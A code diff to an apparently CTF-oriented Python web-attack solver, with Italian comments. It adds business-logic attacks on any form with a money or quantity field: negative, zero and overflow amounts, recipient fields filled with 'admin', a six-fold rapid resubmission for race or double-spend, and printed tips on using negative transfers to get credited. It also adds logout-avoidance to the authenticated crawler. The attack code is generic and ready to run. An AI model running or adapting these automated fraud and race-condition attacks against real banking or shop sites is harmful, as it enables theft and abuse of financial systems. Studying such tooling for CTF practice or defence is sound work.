@@ -292,6 +292,8 @@ def _scan_resp(grab, body, headers, label):
 # ============================================================================
 
 _SKIP_EXT = re.compile(r'\.(png|jpe?g|gif|svg|ico|woff2?|ttf|map|pdf|zip|mp4|webp)$', re.I)
+# non seguire MAI i link di logout: altrimenti il crawler autenticato si disconnette da solo
+_SKIP_LINK = re.compile(r'(?i)(log[-_]?out|sign[-_]?out|disconnect|deauth|\besci\b|/exit)')
 _SESS_CK = re.compile(r'(?i)^(phpsessid|session|sess|sid|csrf|xsrf|_ga|_gid)$')
 
 
@@ -384,7 +386,8 @@ def crawl(start, depth=2, cap=25):
             nxt.append(loc)
         for m in nxt:
             nu = urllib.parse.urljoin(u, m)
-            if urllib.parse.urlsplit(nu).netloc == host and nu not in seen:
+            if (urllib.parse.urlsplit(nu).netloc == host and nu not in seen
+                    and not _SKIP_LINK.search(nu)):
                 queue.append((nu, d + 1))
     frags = list(dict.fromkeys(frags))
     frags.sort(key=lambda f: 0 if f.startswith("flag{") else (2 if f.endswith("}") else 1))
@@ -552,7 +555,8 @@ def _harvest_authed(start, body, action, grab, got):
               "cart.php", "buy_list.php", "checkout.php", "sell.php", "orders.php"]
     for href in links[:8] + common:
         u = urllib.parse.urljoin(start if href in common else action, href)
-        if urllib.parse.urlsplit(u).netloc != host or _SKIP_EXT.search(u):
+        if (urllib.parse.urlsplit(u).netloc != host or _SKIP_EXT.search(u)
+                or _SKIP_LINK.search(u)):
             continue
         _, h2, b2, _ = http(u, note=f"post-login {href or '/'}")
         _scan_resp(grab, b2, h2, f"post-login {href or '/'}")
@@ -698,25 +702,64 @@ def _oob_signal(text):
                "leggeremo", "clicchera"))
 
 
+_RCPT_RE = re.compile(r'(?i)(^to$|dest|recipient|account|iban|benefic|receiver|^user$|target)')
+
+
+def _logic_fill(f):
+    """Riempie i campi NON-importo con valori validi (destinatario = noi stessi),
+    cosi' l'azione va a buon fine e si vede la reazione del server invece di un
+    rifiuto per campi vuoti."""
+    d = {}
+    for n, ty, v in f["fields"]:
+        if ty in ("submit", "button", "reset", "image", "file") or not n:
+            continue
+        if v:
+            d[n] = v
+        elif ty == "password":
+            d[n] = _LOGIN_USER or "test"
+        elif _RCPT_RE.search(n):
+            d[n] = "admin"          # destinatario "interessante" (non noi stessi: spesso bloccato)
+        else:
+            d[n] = "test"
+    return d
+
+
+def _logic_signal(body):
+    """Reazione del server in una riga: messaggio d'errore o saldo corrente."""
+    b = (body or "").strip()
+    if 0 < len(b) <= 200 and not b[:20].lstrip().startswith("<"):
+        return b.replace("\n", " ")[:120]          # risposta corta = messaggio del server
+    m = re.search(r'/error/\?msg=([^"\'&> ]+)', body or "")
+    if m:
+        return urllib.parse.unquote_plus(m.group(1))[:90]
+    m = re.search(r'(?i)(saldo|balance|credito|punti|wallet)\D{0,8}([0-9][0-9.,]*)', body or "")
+    if m:
+        return f"{m.group(1)} {m.group(2)}"
+    m = re.search(r'([0-9][0-9.,]{2,})\s*(?:₿|BTC|coin|credit|€|\$)', body or "")
+    return "saldo " + m.group(1) if m else ""
+
+
 def _attack_logic(start, inv, got):
-    """Logica di business GENERICA: su ogni form con un campo tipo importo/quantita'
-    prova valori negativi/zero/enormi e un doppio invio (race), cercando la flag o uno
-    sblocco. Vale per bank/shop/voting, non per una singola challenge."""
+    """Logica di business GENERICA: su form con un campo importo/quantita' prova
+    valori negativi/zero/enormi (altri campi riempiti validi) e un doppio invio (race),
+    STAMPANDO la reazione del server. Vale per bank/shop/voting, non per una challenge."""
     grab = _grab(got)
     for f in inv["forms"]:
         nums = [n for n, ty, _ in f["fields"]
                 if n and (_MONEY_RE.search(n) or ty == "number")]
         if not nums:
             continue
-        base = {n: val for n, _, val in f["fields"]}
+        base = _logic_fill(f)
         for n in nums:
             for v in _LOGIC_VALUES:
                 _, hh, bb, _ = _submit(f, dict(base, **{n: v}), f"logica {n}={v}")
+                print(f"      logica {n}={v:>10}  ->  {_logic_signal(bb) or '(nessun segnale)'}")
                 _scan_resp(grab, bb, hh, f"logica {n}={v}")
                 if got:
                     return got
-        for _ in range(5):                       # doppio/multiplo invio: race leggera
+        for _ in range(6):                       # race: stessa azione valida, in rapida successione
             _submit(f, base, "race: invio ripetuto")
+        print("      race: inviato 6x la stessa azione -> controlla il saldo (t)")
         attack_json_cookie(start, got)           # saldo sbloccato -> magari la flag e' in pagina
         if got:
             return got
@@ -1070,7 +1113,7 @@ def attack_login_flow(start, inv, got):
     return got
 
 
-_COMMON_PATHS = ["admin", "login", "logout", "register", "flag", "flags", "secret",
+_COMMON_PATHS = ["admin", "login", "register", "flag", "flags", "secret",
                  "backup", "config", "api", "dashboard", "upload", "uploads", "dev",
                  "test", "debug", "panel", "home", "user", "users", "data", "db",
                  "source", "private", "hidden", "note", "notes", "console"]
@@ -1118,7 +1161,7 @@ def discover_paths(start, pages, got):
     tried = set()
     for c in dict.fromkeys(cand):
         u = urllib.parse.urljoin(origin, c)
-        if u.rstrip("/") in seen or u in tried:
+        if u.rstrip("/") in seen or u in tried or _SKIP_LINK.search(u):
             continue
         tried.add(u)
         if len(tried) > 80:
@@ -2363,7 +2406,9 @@ def _alternatives(url, inv, frags, cand=None, pages=None):
                      + "   (NEGATIVO: spesso ti accredita invece di addebitare)",
                      _form_curl(f, lambda nm, ty, v, n=n: "0" if nm == n else v) + "   (zero/gratis)",
                      _form_curl(f, lambda nm, ty, v, n=n: "999999999" if nm == n else v) + "   (overflow)",
-                     f"./solver race '{act}'   (doppio invio in parallelo: race / doppia spesa)"]
+                     f"./solver race '{act}'   (doppio invio in parallelo: race / doppia spesa)",
+                     "  nota: se 'non puoi inviare a te stesso', registra un 2o conto e usalo "
+                     "come destinatario (il negativo spesso accredita il mittente)"]
             chrome.append(f"prova {n} = -1, 0, 999999999; poi invia 2 volte rapidamente (race)")
         if _has_pow:
             _tv = _tok or "PREFISSO"   # se vuoto: leggilo dalla pagina ('pow: xxxxx')
